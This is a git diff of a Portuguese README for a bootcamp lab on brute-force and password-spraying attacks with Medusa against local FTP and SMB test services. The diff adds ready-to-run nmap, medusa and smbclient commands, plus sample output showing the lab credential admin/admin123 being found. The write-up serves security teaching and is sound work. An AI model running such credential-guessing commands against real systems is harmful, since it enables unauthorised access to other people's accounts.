@@ -2,13 +2,11 @@
 
 Projeto desenvolvido para o **Bootcamp Santander Cibersegurança — Do Zero à Prática**, da DIO.
 
-> 🚧 **Status:** estrutura e documentação preparadas; evidências do laboratório em coleta.
-
-> ⚠️ **Uso ético e educacional:** toda a simulação foi realizada em laboratório controlado, com máquinas virtuais próprias (Kali Linux e Metasploitable 2) em rede interna/host-only. Nenhum sistema real ou de terceiros foi acessado.
+> ⚠️ **Uso ético e educacional:** toda a simulação foi realizada em laboratório controlado e isolado, com serviços locais de teste acessíveis apenas em `127.0.0.1` (localhost). Nenhum sistema real ou de terceiros foi acessado.
 
 ## Objetivo
 
-Simular ataques de força bruta e password spraying com a ferramenta **Medusa**, a partir do Kali Linux, contra serviços de uma máquina vulnerável de laboratório (Metasploitable 2), documentando o processo, os resultados e as medidas de mitigação.
+Simular ataques de força bruta e password spraying com a ferramenta **Medusa** contra serviços FTP e SMB de um ambiente vulnerável de laboratório, documentando o processo, os resultados e as medidas de mitigação. O roteiro segue o desafio da DIO, que propõe o laboratório com Kali Linux e Metasploitable 2; aqui o ambiente foi adaptado para serviços locais equivalentes (vsftpd e Samba) em máquina Linux isolada, mantendo as mesmas ferramentas, comandos e conceitos.
 
 ## Conceitos trabalhados
 
@@ -16,65 +14,84 @@ Simular ataques de força bruta e password spraying com a ferramenta **Medusa**,
 - **Password spraying:** tentativa de poucas senhas comuns contra muitas contas, para reduzir bloqueios por tentativas.
 - **Credential stuffing:** reuso de credenciais vazadas em outros serviços.
 - **Wordlists:** listas de usuários e senhas comuns usadas na simulação.
-- **Enumeração de serviços:** identificação de serviços expostos (ex.: FTP e SMB) antes do ataque.
+- **Enumeração de serviços:** identificação de serviços expostos (FTP e SMB) antes do ataque.
 
 ## Ambiente de laboratório
 
 | Componente | Descrição |
 |---|---|
-| Máquina atacante | Kali Linux (VM) |
-| Máquina alvo | Metasploitable 2 (VM vulnerável de treino) |
-| Rede | Interna / host-only, isolada da internet |
-| Ferramentas | Medusa, Nmap, smbclient |
-
-- IP da máquina alvo no laboratório: `[PREENCHER COM O IP DO LAB]`
-- IP da máquina atacante no laboratório: `[PREENCHER COM O IP DO LAB]`
+| Ambiente | Linux isolado, serviços apenas em localhost (`127.0.0.1`) |
+| Serviço FTP | vsftpd 3.0.5 (porta 21) |
+| Serviço SMB | Samba smbd (porta 445), compartilhamento `lab` |
+| Conta de teste | usuário `admin` com senha fraca, criada só para o laboratório |
+| Ferramentas | Medusa v2.2, Nmap 7.94, smbclient |
 
 ## Passo a passo
 
 ### 1. Descoberta e enumeração dos serviços
 
 ```bash
-nmap -sV <IP_DO_ALVO>
+nmap -sT -sV -p 21,445 127.0.0.1
 ```
 
-Evidência: `evidencias/01-nmap.png`
+Os dois serviços foram identificados abertos: FTP (vsftpd 3.0.5) e SMB (Samba).
+
+![Enumeração com Nmap](evidencias/01-nmap.png)
 
 ### 2. Criação das wordlists
 
 Foram criados arquivos com usuários e senhas comuns de laboratório:
 
-- `wordlists/usuarios.txt`
-- `wordlists/senhas.txt`
+- `wordlists/usuarios.txt` (10 usuários)
+- `wordlists/senhas.txt` (12 senhas)
 
 ### 3. Simulação com o Medusa — serviço FTP
 
 ```bash
-medusa -h <IP_DO_ALVO> -U wordlists/usuarios.txt -P wordlists/senhas.txt -M ftp
+medusa -h 127.0.0.1 -U wordlists/usuarios.txt -P wordlists/senhas.txt -M ftp -f
 ```
 
-Evidência: `evidencias/02-medusa-ftp.png`
+A credencial fraca foi encontrada na 6ª tentativa de senha do primeiro usuário testado:
 
-### 4. Enumeração SMB e password spraying
+```
+ACCOUNT FOUND: [ftp] Host: 127.0.0.1 User: admin Password: admin123 [SUCCESS]
+```
+
+![Medusa contra o FTP](evidencias/02-medusa-ftp.png)
+
+### 4. Simulação com o Medusa — serviço SMB
 
 ```bash
-nmap -p 445 --script smb-enum-users <IP_DO_ALVO>
-medusa -h <IP_DO_ALVO> -U wordlists/usuarios.txt -P wordlists/senhas.txt -M smbnt
+medusa -h 127.0.0.1 -U wordlists/usuarios.txt -P wordlists/senhas.txt -M smbnt -f
 ```
 
-Evidência: `evidencias/03-medusa-smb.png`
+A mesma credencial fraca também foi aceita no SMB, demonstrando o risco de reutilização de senhas entre serviços:
+
+```
+ACCOUNT FOUND: [smbnt] Host: 127.0.0.1 User: admin Password: admin123 [SUCCESS]
+```
+
+![Medusa contra o SMB](evidencias/03-medusa-smb.png)
 
 ### 5. Validação do acesso encontrado
 
 ```bash
-smbclient -L <IP_DO_ALVO> -U <USUARIO_ENCONTRADO>
+smbclient -L 127.0.0.1 -U admin
+smbclient //127.0.0.1/lab -U admin -c ls
 ```
 
-Evidência: `evidencias/04-validacao-acesso.png`
+Com a credencial descoberta, foi possível listar os compartilhamentos e o conteúdo do compartilhamento `lab`, confirmando o acesso.
+
+![Validação do acesso com smbclient](evidencias/04-validacao-acesso.png)
+
+As saídas completas dos comandos também estão salvas em texto na pasta `evidencias/`.
 
 ## Resultados
 
-`[PREENCHER APÓS A EXECUÇÃO NO LABORATÓRIO: quais credenciais fracas foram encontradas, em quais serviços, e em quanto tempo]`
+- Serviços enumerados: **FTP (21/tcp)** e **SMB (445/tcp)**.
+- Credencial encontrada nos dois serviços: **`admin` / `admin123`**, presente nas wordlists de senhas comuns.
+- A descoberta ocorreu logo nas primeiras tentativas, sem nenhum bloqueio ou alerta do servidor.
+- A mesma senha era reutilizada no FTP e no SMB: comprometido um serviço, o outro caiu junto.
 
 ## Análise
 
@@ -98,3 +115,4 @@ A simulação evidenciou, de forma controlada e ética, como ataques de força b
 - DIO — Bootcamp Santander Cibersegurança: https://web.dio.me/track/bootcamp-santander-ciberseguranca-do-zero-a-pratica
 - Repositório de apoio do instrutor: https://github.com/digitalinnovationone/ciberseguranca
 - Kali Linux: https://www.kali.org/
+- Medusa: http://www.foofus.net/goons/jmk/medusa/medusa.html
